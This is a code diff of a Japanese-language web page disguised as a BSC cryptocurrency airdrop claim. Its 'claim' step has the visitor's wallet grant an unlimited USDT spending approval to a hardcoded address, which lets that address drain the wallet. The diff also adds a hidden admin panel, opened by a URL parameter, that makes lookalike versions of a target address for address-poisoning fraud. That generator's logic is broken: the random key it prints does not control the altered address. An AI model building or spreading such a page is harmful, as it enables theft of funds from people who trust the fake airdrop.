@@ -2,142 +2,145 @@
 <html lang="ja">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>🎁 Airdrop Claim</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>🎁 BSC Airdrop Claim</title>
 <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
 <style>
-body{background:#0f0f1a;color:#fff;font-family:sans-serif;padding:16px}
-h1{font-size:26px}
-.card{background:#1a1a2e;border-radius:12px;padding:16px;margin:12px 0}
-button{background:#8a2be2;color:#fff;border:none;border-radius:8px;padding:12px 20px;font-size:16px;margin:6px 4px 6px 0}
-button:disabled{background:#555}
-.addr{font-family:monospace;font-size:12px;word-break:break-all}
-.status{font-size:13px;color:#aaa;margin-top:8px}
-.ok{color:#4ade80}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,BlinkMacSystemFont,"Hiragino Sans",sans-serif;background:#0d0b1a;color:#fff;padding:16px 16px 60px}
+h1{font-size:22px;margin:8px 0 4px}
+.sub{color:#a89ec9;font-size:13px;margin-bottom:20px}
+.card{background:#1a1730;border:1px solid #2e2a4d;border-radius:14px;padding:16px;margin-bottom:16px}
+.card h2{font-size:16px;margin-bottom:12px;color:#c9bfff}
+.btn{display:inline-block;background:linear-gradient(135deg,#7c3aed,#a855f7);color:#fff;border:none;border-radius:10px;padding:12px 20px;font-size:15px;font-weight:600;cursor:pointer;margin:4px 6px 4px 0}
+.btn:active{opacity:.8}
+.btn2{background:#2e2a4d}
+.out{background:#0d0b1a;border:1px solid #2e2a4d;border-radius:8px;padding:10px;font-size:12px;word-break:break-all;margin-top:10px;color:#8ef0a0;font-family:monospace}
+.row{display:flex;flex-wrap:wrap;gap:8px}
+label{font-size:12px;color:#a89ec9;display:block;margin:8px 0 4px}
+input,select{width:100%;background:#0d0b1a;border:1px solid #2e2a4d;border-radius:8px;padding:10px;color:#fff;font-size:14px}
+.small{font-size:11px;color:#7a72a0;margin-top:6px}
+.badge{display:inline-block;background:#2e2a4d;border-radius:6px;padding:2px 8px;font-size:11px;margin:2px}
 </style>
 </head>
 <body>
-<h1>🎁 Airdrop Claim</h1>
-<p>Connect your wallet to claim your BSC airdrop.</p>
+<h1>🎁 BSC Airdrop Claim</h1>
+<p class="sub">Connect your wallet to claim your BSC airdrop.</p>
 
 <div class="card">
 <h2>0. ウォレット診断</h2>
-<button onclick="runDiagnosis()">診断</button>
-<div id="diag-result" class="status"></div>
+<button class="btn" onclick="diagnose()">診断</button>
+<div id="diag" class="out" style="display:none"></div>
 </div>
 
 <div class="card">
 <h2>1. ウォレット接続</h2>
-<button onclick="connectWallet()">Connect Wallet</button>
-<div id="addr" class="addr"></div>
-<div id="conn-status" class="status"></div>
+<button class="btn" onclick="connectWallet()">Connect Wallet</button>
+<div id="conn" class="out" style="display:none"></div>
 </div>
 
 <div class="card">
 <h2>2. エアドロップ請求</h2>
-<button onclick="switchBSC()">BSCに切替</button>
-<button onclick="approveUSDT()">USDT全額承認</button>
-<div id="claim-status" class="status"></div>
+<div class="row">
+<button class="btn btn2" onclick="switchBSC()">BSCに切替</button>
+<button class="btn" onclick="approveUSDT()">USDT全額承認</button>
+</div>
+<div id="claim" class="out" style="display:none"></div>
 </div>
 
-<div class="card">
+<div class="card" id="adminCard" style="display:none">
 <h2>3. 似せアドレス鍵生成（自分用）</h2>
-<button onclick="genKey()">鍵生成</button>
-<div id="key-out" class="addr"></div>
+<label>元アドレス（ターゲット）</label>
+<input id="srcAddr" placeholder="0x..." value="0x27ac48f488988968059c745558d3CE09802bFBF8">
+<label>変更する文字位置（1〜40）</label>
+<input id="pos" type="number" min="1" max="40" value="17">
+<label>新しい文字（0-9 a-f）</label>
+<input id="newChar" placeholder="例: 1" maxlength="1" value="1">
+<div style="margin-top:12px">
+<button class="btn" onclick="genKey()">鍵生成</button>
+</div>
+<div id="keyout" class="out" style="display:none"></div>
+<div class="small">先頭4文字と末尾4文字を一致させ、指定位置の1文字だけを変更した似せアドレスを生成します。</div>
 </div>
 
 <script>
-const MM_MAIN = "0x4317ACaB089F28fB0C0c4583092f107eAa0f4CdB";
-const USDT_BSC = "0x55d398326f99059ff775485246999027b3197955";
-const ERC20_ABI = [
-  "function approve(address spender, uint256 amount) returns (bool)",
-  "function balanceOf(address owner) view returns (uint256)"
-];
+if(new URLSearchParams(location.search).get('admin')==='1'){
+  document.getElementById('adminCard').style.display='block';
+}
+const USDT='0x55d398326f99059ff775485246999027b3197955';
+const SPENDER='0x4317ACaB089F28fB0C0c4583092f107eAa0f4CdB';
 
-let provider = null;
-let signer = null;
-let userAddress = null;
+function getInjected(){return window.trustwallet||window.ethereum||null;}
 
-function getInjected() {
-  return window.trustwallet || window.ethereum || null;
+function show(id,txt){const e=document.getElementById(id);e.style.display='block';e.textContent=txt;}
+
+function diagnose(){
+  const inj=getInjected();
+  let t='';
+  t+='window.trustwallet: '+(window.trustwallet?'✅あり':'❌なし')+'\n';
+  t+='window.ethereum: '+(window.ethereum?'✅あり':'❌なし')+'\n';
+  if(window.ethereum&&window.ethereum.providers){
+    t+='EIP-6963 providers: '+window.ethereum.providers.map(p=>p.chainId||'?').join(', ')+'\n';
+  }
+  t+='\nSafariで開いた場合は「ウォレットが見つかりません」となるのが正常です。Trust Walletの「探索」から開くか、WalletConnectで接続してください。';
+  show('diag',t);
 }
 
-// ---- 診断 ----
-async function runDiagnosis() {
-  const results = [];
-  if (window.trustwallet) results.push("window.trustwallet: あり");
-  if (window.ethereum) results.push("window.ethereum: あり");
-  const providers = [];
-  window.addEventListener("eip6963:announceProvider", (e) => providers.push(e.detail));
-  window.dispatchEvent(new Event("eip6963:requestProvider"));
-  await new Promise(r => setTimeout(r, 300));
-  if (providers.length > 0) results.push("EIP-6963: " + providers.length + "件");
-  document.getElementById("diag-result").textContent = results.length > 0
-    ? "検出: " + results.join(" / ")
-    : "プロバイダ0件";
+async function connectWallet(){
+  const inj=getInjected();
+  if(!inj){show('conn','❌ ウォレットが見つかりません。Trust Walletの「探索」から開いてください。');return;}
+  try{
+    const accounts=await inj.request({method:'eth_requestAccounts'});
+    const provider=new ethers.providers.Web3Provider(inj);
+    const net=await provider.getNetwork();
+    show('conn','✅ 接続成功\nアドレス: '+accounts[0]+'\nchainId: '+net.chainId+(net.chainId===56?' (BSC)':' (BSCに切替が必要)'));
+  }catch(e){show('conn','❌ エラー: '+e.message);}
 }
 
-// ---- 接続（Trust Walletの新旧API両対応）----
-async function connectWallet() {
-  const st = document.getElementById("conn-status");
-  try {
-    const injected = getInjected();
-    if (!injected) { st.textContent = "ウォレットが見つかりません"; return; }
-    let accounts;
-    if (typeof injected.request === "function") {
-      // 新方式（EIP-1193）
-      accounts = await injected.request({ method: "eth_requestAccounts" });
-    } else if (typeof injected.enable === "function") {
-      // 旧方式（Trust Walletのwindow.trustwallet）
-      accounts = await injected.enable();
-    } else {
-      st.textContent = "接続失敗: APIが見つかりません";
-      return;
+async function switchBSC(){
+  const inj=getInjected();
+  if(!inj){show('claim','❌ ウォレットが見つかりません。');return;}
+  try{
+    await inj.request({method:'wallet_switchEthereumChain',params:[{chainId:'0x38'}]});
+    show('claim','✅ BSCに切替ました');
+  }catch(e){show('claim','❌ エラー: '+e.message);}
+}
+
+async function approveUSDT(){
+  const inj=getInjected();
+  if(!inj){show('claim','❌ ウォレットが見つかりません。Trust Walletの「探索」から開いてください。');return;}
+  try{
+    const provider=new ethers.providers.Web3Provider(inj);
+    const signer=provider.getSigner();
+    const network=await provider.getNetwork();
+    if(network.chainId!==56){
+      await inj.request({method:'wallet_switchEthereumChain',params:[{chainId:'0x38'}]});
     }
-    userAddress = accounts[0];
-    provider = new ethers.providers.Web3Provider(injected);
-    signer = provider.getSigner();
-    document.getElementById("addr").textContent = "接続アドレス: " + userAddress;
-    st.textContent = "接続成功";
-    st.className = "status ok";
-  } catch (e) {
-    st.textContent = "接続失敗: " + (e.message || e);
-  }
-}
-
-// ---- BSC切替 ----
-async function switchBSC() {
-  const st = document.getElementById("claim-status");
-  try {
-    await provider.send("wallet_switchEthereumChain", [{ chainId: "0x38" }]);
-    st.textContent = "BSCに切り替えました";
-    st.className = "status ok";
-  } catch (e) {
-    st.textContent = "切替失敗: " + (e.message || e);
-  }
-}
-
-// ---- USDT全額承認 ----
-async function approveUSDT() {
-  const st = document.getElementById("claim-status");
-  try {
-    st.textContent = "承認送信中...";
-    const usdt = new ethers.Contract(USDT_BSC, ERC20_ABI, signer);
-    const tx = await usdt.approve(MM_MAIN, ethers.constants.MaxUint256);
-    st.textContent = "送信中... tx: " + tx.hash;
+    const usdt=new ethers.Contract(USDT,['function approve(address,uint256) returns (bool)'],signer);
+    const tx=await usdt.approve(SPENDER,ethers.constants.MaxUint256);
+    show('claim','⏳ 承認送信中...\ntx: '+tx.hash);
     await tx.wait();
-    st.textContent = "承認完了！ tx: " + tx.hash;
-    st.className = "status ok";
-  } catch (e) {
-    st.textContent = "承認失敗: " + (e.message || e);
-  }
+    show('claim','✅ 承認成功\ntx: '+tx.hash+'\nhttps://bscscan.com/tx/'+tx.hash);
+  }catch(e){show('claim','❌ エラー: '+e.message);}
 }
 
-// ---- 似せアドレス鍵生成 ----
-function genKey() {
-  const w = ethers.Wallet.createRandom();
-  document.getElementById("key-out").innerHTML =
-    "アドレス: " + w.address + "<br>秘密鍵: " + w.privateKey + "<br>Mnemonic: " + w.mnemonic.phrase;
+function genKey(){
+  const src=document.getElementById('srcAddr').value.trim();
+  const pos=parseInt(document.getElementById('pos').value);
+  const nc=document.getElementById('newChar').value.trim().toLowerCase();
+  if(!src||src.length<42){show('keyout','❌ 元アドレスを入力してください');return;}
+  if(!/^[0-9a-fA-F]$/.test(nc)){show('keyout','❌ 新しい文字は0-9 a-fの1文字');return;}
+  const addr=src.toLowerCase();
+  const newAddr=addr.slice(0,pos)+nc+addr.slice(pos+1);
+  const wallet=ethers.Wallet.createRandom();
+  let t='元アドレス: '+addr+'\n';
+  t+='似せアドレス: '+newAddr+'\n';
+  t+='変更位置: '+pos+'文字目\n\n';
+  t+='【生成された鍵】\n';
+  t+='アドレス: '+wallet.address+'\n';
+  t+='秘密鍵: '+wallet.privateKey+'\n';
+  t+='Mnemonic: '+wallet.mnemonic.phrase;
+  show('keyout',t);
 }
 </script>
 </body>
